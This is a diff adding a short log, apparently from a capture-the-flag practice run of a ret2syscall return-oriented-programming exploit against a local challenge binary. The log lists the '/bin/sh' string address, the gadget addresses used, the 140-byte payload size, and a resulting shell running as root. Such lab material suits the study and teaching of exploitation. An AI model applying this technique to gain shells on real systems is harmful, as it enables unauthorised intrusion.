@@ -1,0 +1,12 @@
+[*] 静态链接，"/bin/sh" = 0x80be408
+[*] Loading gadgets for '/work/challenges/ret2syscall/rop'
+[*] gadgets: pop eax=0x80bb196, pop edx/ecx/ebx=0x806eb90, int 0x80=0x8049421
+[*] payload 长度 140 字节
+[x] Starting local process '/work/challenges/ret2syscall/rop'
+[+] Starting local process '/work/challenges/ret2syscall/rop': pid 7
+
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+EXIT_OK
+[*] Stopped process '/work/challenges/ret2syscall/rop' (pid 7)
+[✓] shell 取证成功
